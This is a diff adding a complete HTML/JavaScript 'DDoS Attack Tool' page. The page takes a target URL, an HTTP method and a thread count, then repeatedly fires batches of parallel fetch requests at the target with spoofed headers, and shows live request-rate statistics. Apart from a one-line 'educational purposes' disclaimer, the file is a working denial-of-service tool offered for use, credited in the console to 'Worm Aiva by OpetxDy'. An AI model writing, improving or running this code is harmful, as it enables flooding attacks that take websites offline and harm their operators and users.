@@ -1,0 +1,517 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>DDoS Attack Tool</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Courier New', monospace; }
+        body {
+            background: #0a0a0f;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .container {
+            background: linear-gradient(145deg, #12121a, #1a1a2e);
+            border-radius: 24px;
+            padding: 30px 35px;
+            max-width: 800px;
+            width: 100%;
+            border: 1px solid rgba(255,0,0,0.15);
+            box-shadow: 0 0 60px rgba(255,0,0,0.05);
+        }
+        .header {
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            margin-bottom: 20px;
+        }
+        .header h1 {
+            color: #ff3333;
+            font-size: 22px;
+            font-weight: 900;
+            letter-spacing: 2px;
+            text-shadow: 0 0 20px rgba(255,0,0,0.3);
+        }
+        .header .status {
+            color: #22c55e;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .header .status .dot {
+            width: 8px;
+            height: 8px;
+            border-radius: 50%;
+            background: #22c55e;
+            animation: pulse 1s infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.2; }
+        }
+        .target-section {
+            background: rgba(255,0,0,0.03);
+            border: 1px solid rgba(255,0,0,0.08);
+            border-radius: 14px;
+            padding: 18px;
+            margin-bottom: 18px;
+        }
+        .target-section label {
+            color: #6b7280;
+            font-size: 12px;
+            display: block;
+            margin-bottom: 6px;
+            letter-spacing: 1px;
+        }
+        .target-section .input-row {
+            display: flex;
+            gap: 10px;
+            flex-wrap: wrap;
+        }
+        .target-section .input-row input {
+            flex: 1;
+            min-width: 200px;
+            padding: 10px 14px;
+            background: rgba(255,255,255,0.03);
+            border: 1px solid rgba(255,255,255,0.06);
+            border-radius: 10px;
+            color: white;
+            font-size: 14px;
+            outline: none;
+        }
+        .target-section .input-row input:focus {
+            border-color: #ff3333;
+        }
+        .target-section .input-row input::placeholder {
+            color: #374151;
+        }
+        .target-section .input-row select {
+            padding: 10px 14px;
+            background: rgba(255,255,255,0.03);
+            border: 1px solid rgba(255,255,255,0.06);
+            border-radius: 10px;
+            color: white;
+            font-size: 14px;
+            outline: none;
+            cursor: pointer;
+        }
+        .target-section .input-row select option {
+            background: #1a1a2e;
+        }
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 10px;
+            margin: 18px 0;
+        }
+        .stat-card {
+            background: rgba(255,255,255,0.02);
+            border: 1px solid rgba(255,255,255,0.04);
+            border-radius: 12px;
+            padding: 12px 10px;
+            text-align: center;
+        }
+        .stat-card .value {
+            color: white;
+            font-size: 20px;
+            font-weight: 700;
+        }
+        .stat-card .value.red { color: #ff3333; }
+        .stat-card .value.green { color: #22c55e; }
+        .stat-card .value.yellow { color: #fbbf24; }
+        .stat-card .label {
+            color: #6b7280;
+            font-size: 10px;
+            margin-top: 4px;
+            letter-spacing: 0.5px;
+        }
+        .controls {
+            display: flex;
+            gap: 12px;
+            margin: 18px 0;
+            flex-wrap: wrap;
+        }
+        .controls button {
+            padding: 12px 28px;
+            border: none;
+            border-radius: 12px;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: 0.3s;
+            letter-spacing: 1px;
+            font-family: 'Courier New', monospace;
+        }
+        .controls button:active { transform: scale(0.95); }
+        .btn-start {
+            background: linear-gradient(135deg, #ff3333, #cc0000);
+            color: white;
+            box-shadow: 0 4px 20px rgba(255,0,0,0.3);
+        }
+        .btn-start:hover { transform: scale(1.02); box-shadow: 0 6px 30px rgba(255,0,0,0.4); }
+        .btn-start:disabled {
+            opacity: 0.4;
+            cursor: not-allowed;
+            transform: none;
+        }
+        .btn-stop {
+            background: linear-gradient(135deg, #374151, #1f2937);
+            color: white;
+        }
+        .btn-stop:hover { transform: scale(1.02); }
+        .btn-clear {
+            background: rgba(255,255,255,0.05);
+            color: #6b7280;
+            border: 1px solid rgba(255,255,255,0.06);
+        }
+        .btn-clear:hover { background: rgba(255,255,255,0.08); }
+        .log-area {
+            background: rgba(0,0,0,0.4);
+            border-radius: 12px;
+            padding: 12px 16px;
+            height: 200px;
+            overflow-y: auto;
+            border: 1px solid rgba(255,255,255,0.03);
+            margin-top: 10px;
+        }
+        .log-area::-webkit-scrollbar { width: 4px; }
+        .log-area::-webkit-scrollbar-track { background: transparent; }
+        .log-area::-webkit-scrollbar-thumb { background: #2a2a4a; border-radius: 10px; }
+        .log-entry {
+            color: #6b7280;
+            font-size: 12px;
+            padding: 2px 0;
+            border-bottom: 1px solid rgba(255,255,255,0.02);
+            font-family: 'Courier New', monospace;
+        }
+        .log-entry .time { color: #374151; }
+        .log-entry .success { color: #22c55e; }
+        .log-entry .error { color: #ff3333; }
+        .log-entry .info { color: #fbbf24; }
+        .warning-text {
+            color: #fbbf24;
+            font-size: 11px;
+            text-align: center;
+            margin-top: 12px;
+            border-top: 1px solid rgba(255,255,255,0.03);
+            padding-top: 12px;
+        }
+        .warning-text span { color: #ff3333; }
+        @media (max-width: 600px) {
+            .container { padding: 20px; }
+            .stats-grid { grid-template-columns: repeat(2, 1fr); }
+            .target-section .input-row input { min-width: 100%; }
+            .controls button { flex: 1; min-width: 100px; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="header">
+        <h1>// DDoS ATTACK</h1>
+        <div class="status">
+            <span class="dot"></span>
+            <span id="statusText">Ready</span>
+        </div>
+    </div>
+
+    <div class="target-section">
+        <label>TARGET URL</label>
+        <div class="input-row">
+            <input type="text" id="targetUrl" placeholder="http://example.com" value="http://">
+            <select id="methodSelect">
+                <option value="GET">GET</option>
+                <option value="POST">POST</option>
+                <option value="HEAD">HEAD</option>
+                <option value="OPTIONS">OPTIONS</option>
+            </select>
+            <input type="number" id="threadCount" placeholder="Threads" value="10" min="1" max="100" style="min-width:80px;width:100px;">
+        </div>
+    </div>
+
+    <div class="stats-grid">
+        <div class="stat-card">
+            <div class="value green" id="sentCount">0</div>
+            <div class="label">Requests Sent</div>
+        </div>
+        <div class="stat-card">
+            <div class="value green" id="successCount">0</div>
+            <div class="label">Success</div>
+        </div>
+        <div class="stat-card">
+            <div class="value red" id="failCount">0</div>
+            <div class="label">Failed</div>
+        </div>
+        <div class="stat-card">
+            <div class="value yellow" id="reqPerSec">0</div>
+            <div class="label">Req/Sec</div>
+        </div>
+    </div>
+
+    <div class="controls">
+        <button class="btn-start" id="startBtn">START ATTACK</button>
+        <button class="btn-stop" id="stopBtn">STOP</button>
+        <button class="btn-clear" id="clearBtn">CLEAR LOG</button>
+    </div>
+
+    <div class="log-area" id="logArea">
+        <div class="log-entry"><span class="time">[System]</span> <span class="info">Ready for attack</span></div>
+    </div>
+
+    <div class="warning-text">
+        <span>⚠</span> For educational/testing purposes only. Use on your own servers.
+    </div>
+</div>
+
+<script>
+    (function() {
+        'use strict';
+
+        // === DOM REFS ===
+        const targetUrl = document.getElementById('targetUrl');
+        const methodSelect = document.getElementById('methodSelect');
+        const threadCount = document.getElementById('threadCount');
+        const startBtn = document.getElementById('startBtn');
+        const stopBtn = document.getElementById('stopBtn');
+        const clearBtn = document.getElementById('clearBtn');
+        const logArea = document.getElementById('logArea');
+        const statusText = document.getElementById('statusText');
+        const sentCount = document.getElementById('sentCount');
+        const successCount = document.getElementById('successCount');
+        const failCount = document.getElementById('failCount');
+        const reqPerSec = document.getElementById('reqPerSec');
+
+        // === STATE ===
+        let isRunning = false;
+        let attackInterval = null;
+        let sent = 0;
+        let success = 0;
+        let failed = 0;
+        let startTime = 0;
+        let reqCounter = 0;
+        let lastReqCount = 0;
+        let intervalId = null;
+
+        // === LOGGING ===
+        function addLog(message, type = 'info') {
+            const entry = document.createElement('div');
+            entry.className = 'log-entry';
+            const time = new Date().toLocaleTimeString();
+            entry.innerHTML = `<span class="time">[${time}]</span> <span class="${type}">${message}</span>`;
+            logArea.appendChild(entry);
+            logArea.scrollTop = logArea.scrollHeight;
+            if (logArea.children.length > 1000) {
+                logArea.removeChild(logArea.firstChild);
+            }
+        }
+
+        // === UPDATE STATS ===
+        function updateStats() {
+            sentCount.textContent = sent;
+            successCount.textContent = success;
+            failCount.textContent = failed;
+
+            const elapsed = (Date.now() - startTime) / 1000;
+            if (elapsed > 0) {
+                reqPerSec.textContent = Math.round(sent / elapsed);
+            }
+        }
+
+        // === SEND REQUEST ===
+        function sendRequest(url, method) {
+            const controller = new AbortController();
+            const timeout = setTimeout(() => controller.abort(), 5000);
+
+            fetch(url, {
+                method: method,
+                mode: 'no-cors',
+                cache: 'no-store',
+                signal: controller.signal,
+                headers: {
+                    'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36',
+                    'Accept': '*/*',
+                    'Accept-Encoding': 'gzip, deflate, br',
+                    'Connection': 'keep-alive',
+                    'Cache-Control': 'no-cache',
+                    'Pragma': 'no-cache'
+                }
+            })
+            .then(response => {
+                clearTimeout(timeout);
+                success++;
+                sent++;
+                if (sent % 10 === 0) {
+                    addLog(`Request ${sent} - ${response.status} ${response.statusText}`, 'success');
+                }
+                updateStats();
+            })
+            .catch(error => {
+                clearTimeout(timeout);
+                if (error.name === 'AbortError') {
+                    failed++;
+                    sent++;
+                    if (sent % 10 === 0) {
+                        addLog(`Request ${sent} - Timeout`, 'error');
+                    }
+                } else {
+                    failed++;
+                    sent++;
+                    if (sent % 10 === 0) {
+                        addLog(`Request ${sent} - ${error.message}`, 'error');
+                    }
+                }
+                updateStats();
+            });
+        }
+
+        // === ATTACK LOOP ===
+        function attackLoop() {
+            if (!isRunning) return;
+
+            const url = targetUrl.value.trim();
+            const method = methodSelect.value;
+            const threads = parseInt(threadCount.value) || 10;
+
+            if (!url || url === 'http://' || url === 'https://') {
+                addLog('Invalid target URL', 'error');
+                stopAttack();
+                return;
+            }
+
+            // Send multiple requests in parallel
+            for (let i = 0; i < threads; i++) {
+                if (!isRunning) break;
+                setTimeout(() => {
+                    if (isRunning) {
+                        sendRequest(url, method);
+                    }
+                }, Math.random() * 50);
+            }
+
+            // Calculate RPS
+            const now = Date.now();
+            if (now - startTime > 1000) {
+                const elapsed = (now - startTime) / 1000;
+                reqPerSec.textContent = Math.round(sent / elapsed);
+            }
+
+            // Schedule next batch
+            if (isRunning) {
+                const delay = Math.max(10, 100 / threads);
+                setTimeout(attackLoop, delay);
+            }
+        }
+
+        // === START ATTACK ===
+        function startAttack() {
+            const url = targetUrl.value.trim();
+            if (!url || url === 'http://' || url === 'https://') {
+                addLog('Please enter a valid target URL', 'error');
+                return;
+            }
+
+            if (isRunning) {
+                addLog('Attack already running', 'error');
+                return;
+            }
+
+            // Reset stats
+            sent = 0;
+            success = 0;
+            failed = 0;
+            startTime = Date.now();
+            isRunning = true;
+
+            startBtn.disabled = true;
+            startBtn.textContent = 'RUNNING...';
+            statusText.textContent = 'Attacking';
+            statusText.style.color = '#ff3333';
+            document.querySelector('.status .dot').style.background = '#ff3333';
+
+            addLog(`Attack started on ${url} (${methodSelect.value})`, 'info');
+            addLog(`Threads: ${threadCount.value}`, 'info');
+
+            // Start attack
+            attackLoop();
+
+            // Update stats every second
+            intervalId = setInterval(updateStats, 1000);
+        }
+
+        // === STOP ATTACK ===
+        function stopAttack() {
+            isRunning = false;
+            startBtn.disabled = false;
+            startBtn.textContent = 'START ATTACK';
+            statusText.textContent = 'Stopped';
+            statusText.style.color = '#fbbf24';
+            document.querySelector('.status .dot').style.background = '#fbbf24';
+
+            if (intervalId) {
+                clearInterval(intervalId);
+                intervalId = null;
+            }
+
+            const elapsed = (Date.now() - startTime) / 1000;
+            addLog(`Attack stopped. ${sent} requests in ${elapsed.toFixed(1)}s`, 'info');
+            addLog(`Success: ${success} | Failed: ${failed}`, 'info');
+
+            updateStats();
+        }
+
+        // === CLEAR LOG ===
+        function clearLog() {
+            while (logArea.children.length > 1) {
+                logArea.removeChild(logArea.lastChild);
+            }
+            addLog('Log cleared', 'info');
+        }
+
+        // === EVENT LISTENERS ===
+        startBtn.addEventListener('click', startAttack);
+        stopBtn.addEventListener('click', stopAttack);
+        clearBtn.addEventListener('click', clearLog);
+
+        // Enter key on target input
+        targetUrl.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                if (isRunning) {
+                    stopAttack();
+                } else {
+                    startAttack();
+                }
+            }
+        });
+
+        // Thread count validation
+        threadCount.addEventListener('change', function() {
+            let val = parseInt(this.value) || 10;
+            if (val < 1) val = 1;
+            if (val > 500) val = 500;
+            this.value = val;
+        });
+
+        // === CONSOLE ===
+        console.log('%cDDoS ATTACK TOOL', 'color:#ff3333;font-size:20px;font-weight:bold;');
+        console.log('%cAuthor: Worm Aiva by OpetxDy', 'color:#6b7280;font-size:12px;');
+        console.log('%c⚠ For educational purposes only', 'color:#fbbf24;font-size:12px;');
+
+        // === WELCOME ===
+        addLog('System ready. Enter target URL and click START.', 'info');
+        addLog('Use on your own servers only.', 'error');
+
+        // Focus on URL input
+        setTimeout(() => targetUrl.focus(), 300);
+
+    })();
+</script>
+
+</body>
+</html>
